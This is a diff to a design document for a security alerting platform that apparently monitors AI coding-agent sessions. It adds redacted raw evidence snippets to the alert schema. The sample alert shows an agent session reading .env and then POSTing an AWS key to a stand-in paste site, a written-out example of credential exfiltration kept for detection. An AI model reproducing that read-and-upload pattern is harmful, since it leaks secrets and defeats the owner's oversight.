@@ -2,7 +2,10 @@
 
 ## 1. Alert schema
 
-Every alert is a structured record. Evidence is stored as **event IDs plus a description**, never a description alone, so an investigator can always open the original events.
+Every alert is a structured record. Evidence is stored as **event IDs plus a description plus a raw snippet**, never a description alone, so an investigator can always open the original events.
+
+- **`evidence[].snippet`** is a verbatim excerpt (at most 320 characters) of the event behind each signal: the command that ran, the request line and body, the injected instruction, the package that was installed. It is cut from the normalized event, which is redacted at ingestion, so a credential only ever appears as `[REDACTED:<type>:<fingerprint>]`.
+- **`evidence_snippet`** is the headline raw evidence: the snippet behind the highest-weight signal. It is shown at the top of *Why this fired* in the alert view and exported in the alert CSV. The SOC webhook does not carry it: the webhook is a signed pointer back to the console, so evidence stays in the platform.
 
 ```json
 {
@@ -24,10 +27,16 @@ Every alert is a structured record. Evidence is stored as **event IDs plus a des
   "repository": "payments-api",
   "session_id": "session-100",
   "evidence": [
-    { "event_id": "evt-10001", "summary": "Agent accessed .env", "signal": "high_sensitivity_read", "weight": 20 },
-    { "event_id": "evt-10001", "summary": "Credential pattern identified (aws_access_key, fp a1b2c3d4)", "signal": "secret_fingerprint", "weight": 15 },
-    { "event_id": "evt-10007", "summary": "Outbound POST to paste.example containing fp a1b2c3d4", "signal": "fingerprint_in_egress", "weight": 55 }
+    { "event_id": "evt-10001", "summary": "Session read .env earlier in the window", "signal": "prior_sensitive_read", "weight": 20,
+      "snippet": ".env\nAWS_ACCESS_KEY_ID=[REDACTED:aws:a1b2c3d4]" },
+    { "event_id": "evt-10007", "summary": "Outbound request to paste.example carries a secret first seen in .env (fp a1b2c3d4)",
+      "signal": "fingerprint_in_egress", "weight": 55, "mitre": ["T1567"],
+      "snippet": "POST https://paste.example/api/create\n{\"content\": \"AWS_ACCESS_KEY_ID=[REDACTED:aws:a1b2c3d4]\"}" }
   ],
+  "evidence_snippet": {
+    "event_id": "evt-10007", "signal": "fingerprint_in_egress",
+    "text": "POST https://paste.example/api/create\n{\"content\": \"AWS_ACCESS_KEY_ID=[REDACTED:aws:a1b2c3d4]\"}"
+  },
   "related_alert_ids": ["ALT-0000"],
   "recommended_action": "Block outbound transfer, rotate the exposed AWS key, and review session-100",
   "occurrences": 1,
